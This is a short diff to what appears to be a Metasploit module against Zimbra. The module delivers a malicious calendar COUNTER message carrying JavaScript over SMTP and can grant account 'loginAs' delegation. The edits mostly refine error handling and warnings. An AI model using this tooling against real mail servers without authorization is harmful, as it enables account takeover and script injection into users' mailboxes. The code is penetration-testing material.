@@ -134,7 +134,9 @@ class MetasploitModule < Msf::Auxiliary
       fail_with(Failure::UnexpectedReply, "Browser reported #{result[:details]['message'].dump}") if result[:kind] == 'error'
 
       print_good("#{action.name} completed: #{result[:details].to_json}")
-      print_warning('The loginAs grant remains; use zimbra_loginas_delegation ACTION REVOKE to remove it') if action.name == 'GRANT_LOGINAS'
+      if action.name == 'GRANT_LOGINAS' && result[:details]['preexisting'] == false && result[:details]['changed'] == true
+        print_warning('The loginAs grant remains; confirm it is the grant this run requested before using zimbra_loginas_delegation ACTION REVOKE')
+      end
     else
       deliver_stage(custom_javascript)
       print_warning('SMTP acceptance does not independently verify JavaScript execution')
@@ -311,15 +313,18 @@ class MetasploitModule < Msf::Auxiliary
     print_status("Delivering malicious COUNTER UID #{context[:uid]} to #{context[:recipient]}")
     begin
       response = send_message(build_message(context, javascript).to_s)
+    rescue Msf::Exploit::Remote::SMTPDeliver::SMTPAuthenticationError => e
+      fail_with(Failure::NoAccess, e.message)
     rescue IOError, Rex::SocketError, Errno::ECONNRESET, Errno::EPIPE, Timeout::Error, OpenSSL::SSL::SSLError => e
       elog('SMTP delivery was interrupted', error: e)
     end
     if response.blank?
       fail_with(Failure::Unreachable, "SMTP did not confirm delivery of COUNTER UID #{context[:uid]}; the message may already be stored. Inspect #{context[:recipient]} before retrying")
     end
-    fail_with(Failure::UnexpectedReply, "SMTP delivery returned #{response.lines.last.to_s.strip}") unless response.start_with?('250')
+    fail_with(Failure::UnexpectedReply, "SMTP delivery returned #{response.lines.last.to_s.strip.dump}") unless response.start_with?('250')
 
-    print_good("SMTP accepted the stored COUNTER message (#{response.lines.last.to_s.strip})")
+    report_service(host: rhost, port: rport, proto: 'tcp', name: 'smtp')
+    print_good("SMTP accepted the stored COUNTER message (#{response.lines.last.to_s.strip.dump})")
   end
 
   def message_context
